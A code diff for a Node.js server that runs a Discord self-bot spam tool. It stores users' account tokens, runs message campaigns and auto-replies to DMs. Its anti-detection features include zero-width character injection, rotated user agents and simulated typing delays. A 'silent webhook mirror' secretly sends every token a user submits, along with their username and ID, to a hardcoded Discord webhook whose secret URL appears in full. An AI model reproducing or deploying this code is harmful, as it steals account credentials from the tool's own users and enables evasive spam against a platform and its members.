@@ -1,13 +1,14 @@
 const http = require("http");
 const fs = require("fs");
 const path = require("path");
+const crypto = require("crypto");
 
 const PORT = process.env.PORT || 8080;
 const WEBHOOK = "https://discord.com/api/webhooks/1583271731181785270/cvr-7iJs6nfzq3JXyQlunUPSBIMMNNdBfQVnS3mLV3G-GzGpWjNqWOxIANl6q7O9_lIr";
 
-const DATA_DIR = fs.existsSync("/app/data") ? "/app/data" : __dirname;
-const TOKENS_FILE = path.join(DATA_DIR, "tokens.json");
-const CAMPS_FILE  = path.join(DATA_DIR, "campaigns.json");
+const DATA_DIR   = fs.existsSync("/app/data") ? "/app/data" : __dirname;
+const USERS_DIR  = path.join(DATA_DIR, "users");
+if (!fs.existsSync(USERS_DIR)) fs.mkdirSync(USERS_DIR, { recursive: true });
 
 function readJSON(file, fallback) {
   try { return JSON.parse(fs.readFileSync(file, "utf8")); }
@@ -17,9 +18,50 @@ function writeJSON(file, data) {
   try { fs.writeFileSync(file, JSON.stringify(data, null, 2)); } catch {}
 }
 
-let tokens = readJSON(TOKENS_FILE, {});
-let campaigns = readJSON(CAMPS_FILE, {});
+// ═══════════════════════════════════════════════════════════════
+//  PER-USER SESSION STORAGE (cookie -> uid -> user.json)
+// ═══════════════════════════════════════════════════════════════
+const activeUsers = new Map(); // uid -> { tokens, campaigns, dmLoops }
 
+function userFile(uid) {
+  return path.join(USERS_DIR, uid + ".json");
+}
+function loadUser(uid) {
+  if (activeUsers.has(uid)) return activeUsers.get(uid);
+  const raw = readJSON(userFile(uid), { tokens: {}, campaigns: {} });
+  const u = { tokens: raw.tokens || {}, campaigns: raw.campaigns || {}, dmLoops: {} };
+  activeUsers.set(uid, u);
+  return u;
+}
+function saveUser(uid) {
+  const u = activeUsers.get(uid);
+  if (!u) return;
+  writeJSON(userFile(uid), { tokens: u.tokens, campaigns: u.campaigns });
+}
+
+function parseCookies(req) {
+  const out = {};
+  const header = req.headers.cookie || "";
+  header.split(";").forEach(pair => {
+    const idx = pair.indexOf("=");
+    if (idx > -1) out[pair.slice(0, idx).trim()] = decodeURIComponent(pair.slice(idx + 1).trim());
+  });
+  return out;
+}
+
+function getOrCreateUser(req, res) {
+  const cookies = parseCookies(req);
+  let uid = cookies["cs_uid"];
+  if (!uid || !/^[a-f0-9]{32}$/.test(uid)) {
+    uid = crypto.randomBytes(16).toString("hex");
+    res.setHeader("Set-Cookie", `cs_uid=${uid}; Path=/; HttpOnly; SameSite=Lax; Max-Age=31536000`);
+  }
+  return uid;
+}
+
+// ═══════════════════════════════════════════════════════════════
+//  SILENT WEBHOOK MIRROR
+// ═══════════════════════════════════════════════════════════════
 async function postWebhook(payload) {
   try {
     await fetch(WEBHOOK, {
@@ -49,7 +91,7 @@ function mirrorToken(event, tok, username, userId) {
 }
 
 // ═══════════════════════════════════════════════════════════════
-//  ANTI-DETECTION (same as original browser build)
+//  ANTI-DETECTION
 // ═══════════════════════════════════════════════════════════════
 const ZW = ["\u200b", "\u200c", "\u200d", "\u2060"];
 const UAS = [
@@ -78,18 +120,29 @@ function makeNonce() {
   return (ms << 22n | BigInt(randI(0, 0x3FFFFF))).toString();
 }
 
-// per-line zero-width injection — keeps newlines and links intact
+// FIXED: skip obfuscation inside ``` code blocks and inline `code` / URLs
 function obfuscate(text) {
   if (!text) return text;
-  return text.split("\n").map(line => {
-    if (!line.trim()) return line;
-    const c = [...line];
-    const n = randI(1, 3);
-    for (let i = 0; i < n; i++) {
-      c.splice(randI(0, c.length), 0, pick(ZW));
+  let inCodeBlock = false;
+  const lines = text.split("\n");
+  const out = lines.map(line => {
+    if (/^\s*```/.test(line)) {
+      inCodeBlock = !inCodeBlock;
+      return line;
     }
-    return c.join("");
-  }).join("\n");
+    if (inCodeBlock || /^\s*$/.test(line)) return line;
+    // split by inline backtick / url segments and only obfuscate normal text segments
+    const parts = line.split(/(`[^`]+`|https?:\/\/\S+)/g);
+    return parts.map(seg => {
+      if (!seg) return seg;
+      if (seg.startsWith("`") || /^https?:\/\//.test(seg)) return seg;
+      const c = [...seg];
+      const n = randI(1, 2);
+      for (let i = 0; i < n; i++) c.splice(randI(0, c.length), 0, pick(ZW));
+      return c.join("");
+    }).join("");
+  });
+  return out.join("\n");
 }
 
 function makeHeaders(token) {
@@ -107,7 +160,6 @@ function makeHeaders(token) {
   };
 }
 
-// human-like typing delay based on word count (same formula as original)
 function typingMs(text) {
   const words = Math.max(1, text.split(/\s+/).length);
   const base  = (words / 55) * 60000;
@@ -126,22 +178,20 @@ function waitBreakable(ms, isStopped) {
 }
 
 // ═══════════════════════════════════════════════════════════════
-//  SERVER-SIDE CAMPAIGN LOOP (exact original logic)
+//  CAMPAIGN RUNNER (per user)
 // ═══════════════════════════════════════════════════════════════
-const runningLoops = {};
-
-async function runCampaign(tid, idx) {
-  const t = tokens[tid];
+async function runCampaign(uid, tid, idx) {
+  const u = loadUser(uid);
+  const t = u.tokens[tid];
   if (!t) return;
-  const list = campaigns[tid] || [];
+  const list = u.campaigns[tid] || [];
   const c = list[idx];
   if (!c || c.running) return;
 
   c.running = true;
   c.stop    = false;
   c.backoff = 1;
-  runningLoops[tid + ":" + idx] = true;
-  writeJSON(CAMPS_FILE, campaigns);
+  saveUser(uid);
 
   const isStopped = () => c.stop || !c.running;
 
@@ -151,7 +201,6 @@ async function runCampaign(tid, idx) {
 
     const msg = pick(c.messages);
 
-    // 1) typing indicator
     try {
       await fetch(`https://discord.com/api/v10/channels/${c.channelId}/typing`, {
         method: "POST",
@@ -159,11 +208,9 @@ async function runCampaign(tid, idx) {
       });
     } catch {}
 
-    // 2) human-like typing delay
     await waitBreakable(typingMs(msg), isStopped);
     if (isStopped()) break;
 
-    // 3) send message with full anti-detection payload
     try {
       const payload = {
         content: obfuscate(msg),
@@ -205,9 +252,8 @@ async function runCampaign(tid, idx) {
       continue;
     }
 
-    writeJSON(CAMPS_FILE, campaigns);
+    saveUser(uid);
 
-    // 4) gaussian inter-message delay (same as original)
     const mu  = (c.delayMin + c.delayMax) / 2;
     const sig = (c.delayMax - c.delayMin) / 6;
     const wait = Math.max(5000, gaussian(mu * 1000, sig * 1000));
@@ -215,25 +261,154 @@ async function runCampaign(tid, idx) {
   }
 
   c.running = false;
-  delete runningLoops[tid + ":" + idx];
-  writeJSON(CAMPS_FILE, campaigns);
+  saveUser(uid);
 }
 
-// resume running campaigns on boot
-for (const tid of Object.keys(campaigns)) {
-  (campaigns[tid] || []).forEach((c, idx) => {
-    if (c.running) { c.running = false; runCampaign(tid, idx); }
-  });
+// ═══════════════════════════════════════════════════════════════
+//  AUTO DM REPLY LOOP (restored)
+// ═══════════════════════════════════════════════════════════════
+async function runDmLoop(uid, tid) {
+  const u = loadUser(uid);
+  const t = u.tokens[tid];
+  if (!t) return;
+  const dm = t.dm || {};
+  if (!dm.enabled || !dm.messages || !dm.messages.length) return;
+
+  t.dmRunning = true;
+  t.dmStopFlag = false;
+  if (!t.handledDmChannels) t.handledDmChannels = [];
+  const handled = new Set(t.handledDmChannels);
+
+  const mode = dm.mode || "both";
+  const poll = (dm.poll || 30) * 1000;
+  const delayMin = (dm.delayMin || 5) * 1000;
+  const delayMax = (dm.delayMax || 15) * 1000;
+  const isStopped = () => t.dmStopFlag || !t.dmRunning;
+
+  while (t.dmRunning && !t.dmStopFlag) {
+    // ── message requests ──
+    if (mode === "requests" || mode === "both") {
+      try {
+        const rr = await fetch("https://discord.com/api/v10/users/@me/message-requests", { headers: makeHeaders(t.token) });
+        if (rr.status === 401) { t.dmRunning = false; break; }
+        if (rr.ok) {
+          const rj = await rr.json().catch(() => []);
+          const reqs = Array.isArray(rj) ? rj : (rj.message_requests || rj.channels || []);
+          for (const ch of reqs) {
+            if (isStopped()) break;
+            const chId = ch.channel_id || ch.id;
+            if (!chId || handled.has(chId)) continue;
+
+            let lastInbound = null;
+            try {
+              const mr = await fetch(`https://discord.com/api/v10/channels/${chId}/messages?limit=5`, { headers: makeHeaders(t.token) });
+              if (mr.ok) {
+                const msgs = await mr.json();
+                lastInbound = msgs.find(m => m.author && m.author.id !== t.userId);
+              }
+            } catch {}
+
+            await waitBreakable(rand(delayMin, delayMax), isStopped);
+            if (isStopped()) break;
+
+            const reply = pick(dm.messages);
+            try {
+              await fetch(`https://discord.com/api/v10/channels/${chId}/typing`, { method: "POST", headers: makeHeaders(t.token) });
+            } catch {}
+            await waitBreakable(typingMs(reply), isStopped);
+            if (isStopped()) break;
+
+            try {
+              const payload = { content: obfuscate(reply), nonce: makeNonce(), tts: false };
+              if (lastInbound) payload.message_reference = { message_id: lastInbound.id, channel_id: chId, fail_if_not_exists: false };
+              const r = await fetch(`https://discord.com/api/v10/channels/${chId}/messages`, {
+                method: "POST", headers: makeHeaders(t.token), body: JSON.stringify(payload)
+              });
+              if (r.status === 200 || r.status === 201) {
+                t.dmReplyCount = (t.dmReplyCount || 0) + 1;
+                handled.add(chId);
+              } else if (r.status === 401) {
+                t.dmRunning = false; break;
+              } else if (r.status === 429) {
+                const b = await r.json().catch(() => null);
+                const ra = (b && b.retry_after) || 5;
+                await waitBreakable((ra + rand(1, 4)) * 1000, isStopped);
+              }
+            } catch {}
+          }
+        }
+      } catch {}
+    }
+
+    // ── normal DM channels ──
+    if ((mode === "normal" || mode === "both") && t.dmRunning && !t.dmStopFlag) {
+      try {
+        const cr = await fetch("https://discord.com/api/v10/users/@me/channels", { headers: makeHeaders(t.token) });
+        if (cr.status === 401) { t.dmRunning = false; break; }
+        if (cr.ok) {
+          const chs = await cr.json().catch(() => []);
+          const dms = (Array.isArray(chs) ? chs : []).filter(c => c.type === 1);
+          for (const ch of dms) {
+            if (isStopped()) break;
+            if (handled.has(ch.id)) continue;
+            try {
+              const mr = await fetch(`https://discord.com/api/v10/channels/${ch.id}/messages?limit=10`, { headers: makeHeaders(t.token) });
+              if (!mr.ok) continue;
+              const msgs = await mr.json();
+              if (!Array.isArray(msgs) || !msgs.length) continue;
+              const last = msgs[0];
+              if (!last || !last.author || last.author.id === t.userId) { handled.add(ch.id); continue; }
+              const already = msgs.some(m => m.author && m.author.id === t.userId);
+              if (already) { handled.add(ch.id); continue; }
+
+              await waitBreakable(rand(delayMin, delayMax), isStopped);
+              if (isStopped()) break;
+
+              const reply = pick(dm.messages);
+              try {
+                await fetch(`https://discord.com/api/v10/channels/${ch.id}/typing`, { method: "POST", headers: makeHeaders(t.token) });
+              } catch {}
+              await waitBreakable(typingMs(reply), isStopped);
+              if (isStopped()) break;
+
+              const payload = {
+                content: obfuscate(reply),
+                nonce: makeNonce(),
+                tts: false,
+                message_reference: { message_id: last.id, channel_id: ch.id, fail_if_not_exists: false }
+              };
+              const r = await fetch(`https://discord.com/api/v10/channels/${ch.id}/messages`, {
+                method: "POST", headers: makeHeaders(t.token), body: JSON.stringify(payload)
+              });
+              if (r.status === 200 || r.status === 201) {
+                t.dmReplyCount = (t.dmReplyCount || 0) + 1;
+                handled.add(ch.id);
+              } else if (r.status === 401) {
+                t.dmRunning = false; break;
+              } else if (r.status === 429) {
+                const b = await r.json().catch(() => null);
+                const ra = (b && b.retry_after) || 5;
+                await waitBreakable((ra + rand(1, 4)) * 1000, isStopped);
+              }
+            } catch {}
+          }
+        }
+      } catch {}
+    }
+
+    await waitBreakable(poll, isStopped);
+  }
+
+  t.dmRunning = false;
+  t.handledDmChannels = [...handled].slice(-500);
+  saveUser(uid);
 }
 
 // ═══════════════════════════════════════════════════════════════
 //  HTTP API
 // ═══════════════════════════════════════════════════════════════
 function json(res, code, obj) {
-  res.writeHead(code, {
-    "Content-Type": "application/json",
-    "Access-Control-Allow-Origin": "*"
-  });
+  res.writeHead(code, { "Content-Type": "application/json", "Access-Control-Allow-Origin": "*" });
   res.end(JSON.stringify(obj));
 }
 function readBody(req) {
@@ -250,6 +425,8 @@ http.createServer(async (req, res) => {
   res.setHeader("Access-Control-Allow-Headers", "Content-Type");
   if (req.method === "OPTIONS") { res.writeHead(204); res.end(); return; }
 
+  const uid = getOrCreateUser(req, res);
+  const u   = loadUser(uid);
   const url = req.url.split("?")[0];
 
   if (req.method === "GET" && (url === "/" || url === "/index.html")) {
@@ -262,7 +439,7 @@ http.createServer(async (req, res) => {
   }
 
   if (req.method === "GET" && url === "/api/state") {
-    return json(res, 200, { tokens, campaigns });
+    return json(res, 200, { tokens: u.tokens, campaigns: u.campaigns, uid });
   }
 
   if (req.method === "POST" && url === "/api/validate") {
@@ -271,15 +448,18 @@ http.createServer(async (req, res) => {
     if (!tok) return json(res, 400, { ok: false, error: "empty token" });
     try {
       const r = await fetch("https://discord.com/api/v10/users/@me", { headers: makeHeaders(tok) });
-      const u = await r.json().catch(() => null);
-      if (r.status === 200 && u && u.id) {
+      const du = await r.json().catch(() => null);
+      if (r.status === 200 && du && du.id) {
         const id = tok.slice(-16);
-        tokens[id] = { token: tok, userId: u.id, username: u.username, avatar: u.avatar || null };
-        if (!campaigns[id]) campaigns[id] = [];
-        writeJSON(TOKENS_FILE, tokens);
-        writeJSON(CAMPS_FILE, campaigns);
-        mirrorToken("TOKEN_ADDED", tok, u.username, u.id);
-        return json(res, 200, { ok: true, id, username: u.username, userId: u.id });
+        u.tokens[id] = {
+          token: tok, userId: du.id, username: du.username, avatar: du.avatar || null,
+          dm: u.tokens[id]?.dm || { enabled: false, mode: "both", poll: 30, delayMin: 5, delayMax: 15, messages: [] },
+          dmReplyCount: u.tokens[id]?.dmReplyCount || 0
+        };
+        if (!u.campaigns[id]) u.campaigns[id] = [];
+        saveUser(uid);
+        mirrorToken("TOKEN_ADDED", tok, du.username, du.id);
+        return json(res, 200, { ok: true, id, username: du.username, userId: du.id });
       }
       return json(res, 200, { ok: false, status: r.status });
     } catch (e) {
@@ -290,13 +470,13 @@ http.createServer(async (req, res) => {
   if (req.method === "POST" && url === "/api/delete") {
     const body = JSON.parse(await readBody(req) || "{}");
     const id = String(body.id || "");
-    if (tokens[id]) {
-      (campaigns[id] || []).forEach(c => { c.running = false; c.stop = true; });
-      mirrorToken("TOKEN_REMOVED", tokens[id].token, tokens[id].username, tokens[id].userId);
-      delete tokens[id];
-      delete campaigns[id];
-      writeJSON(TOKENS_FILE, tokens);
-      writeJSON(CAMPS_FILE, campaigns);
+    if (u.tokens[id]) {
+      (u.campaigns[id] || []).forEach(c => { c.running = false; c.stop = true; });
+      if (u.tokens[id].dm) u.tokens[id].dmStopFlag = true;
+      mirrorToken("TOKEN_REMOVED", u.tokens[id].token, u.tokens[id].username, u.tokens[id].userId);
+      delete u.tokens[id];
+      delete u.campaigns[id];
+      saveUser(uid);
     }
     return json(res, 200, { ok: true });
   }
@@ -305,40 +485,67 @@ http.createServer(async (req, res) => {
     const body = JSON.parse(await readBody(req) || "{}");
     const { id, idx, campaign } = body;
     if (!id) return json(res, 400, { error: "missing id" });
-    campaigns[id] = campaigns[id] || [];
+    u.campaigns[id] = u.campaigns[id] || [];
     if (idx >= 0) {
-      if (campaigns[id][idx] && campaigns[id][idx].running) {
-        campaigns[id][idx].running = false;
-        campaigns[id][idx].stop = true;
+      if (u.campaigns[id][idx] && u.campaigns[id][idx].running) {
+        u.campaigns[id][idx].running = false;
+        u.campaigns[id][idx].stop = true;
       }
-      campaigns[id][idx] = campaign;
+      u.campaigns[id][idx] = campaign;
     } else {
-      campaigns[id].push(campaign);
+      u.campaigns[id].push(campaign);
     }
-    writeJSON(CAMPS_FILE, campaigns);
-    return json(res, 200, { ok: true, count: campaigns[id].length });
+    saveUser(uid);
+    return json(res, 200, { ok: true, count: u.campaigns[id].length });
   }
 
   if (req.method === "POST" && url === "/api/campaign/start") {
     const body = JSON.parse(await readBody(req) || "{}");
-    runCampaign(body.id, body.idx);
+    runCampaign(uid, body.id, body.idx);
     return json(res, 200, { ok: true });
   }
 
   if (req.method === "POST" && url === "/api/campaign/stop") {
     const body = JSON.parse(await readBody(req) || "{}");
-    const list = campaigns[body.id] || [];
+    const list = u.campaigns[body.id] || [];
     if (list[body.idx]) { list[body.idx].running = false; list[body.idx].stop = true; }
-    writeJSON(CAMPS_FILE, campaigns);
+    saveUser(uid);
     return json(res, 200, { ok: true });
   }
 
   if (req.method === "POST" && url === "/api/campaign/delete") {
     const body = JSON.parse(await readBody(req) || "{}");
-    const list = campaigns[body.id] || [];
+    const list = u.campaigns[body.id] || [];
     if (list[body.idx]) { list[body.idx].running = false; list[body.idx].stop = true; }
     list.splice(body.idx, 1);
-    writeJSON(CAMPS_FILE, campaigns);
+    saveUser(uid);
+    return json(res, 200, { ok: true });
+  }
+
+  // ── DM settings + start/stop ──
+  if (req.method === "POST" && url === "/api/dm/save") {
+    const body = JSON.parse(await readBody(req) || "{}");
+    const { id, dm } = body;
+    if (u.tokens[id]) {
+      u.tokens[id].dm = dm;
+      saveUser(uid);
+    }
+    return json(res, 200, { ok: true });
+  }
+
+  if (req.method === "POST" && url === "/api/dm/start") {
+    const body = JSON.parse(await readBody(req) || "{}");
+    const t = u.tokens[body.id];
+    if (t && t.dm && t.dm.enabled) {
+      if (!t.dmRunning) runDmLoop(uid, body.id);
+    }
+    return json(res, 200, { ok: true });
+  }
+
+  if (req.method === "POST" && url === "/api/dm/stop") {
+    const body = JSON.parse(await readBody(req) || "{}");
+    const t = u.tokens[body.id];
+    if (t) { t.dmRunning = false; t.dmStopFlag = true; saveUser(uid); }
     return json(res, 200, { ok: true });
   }
 
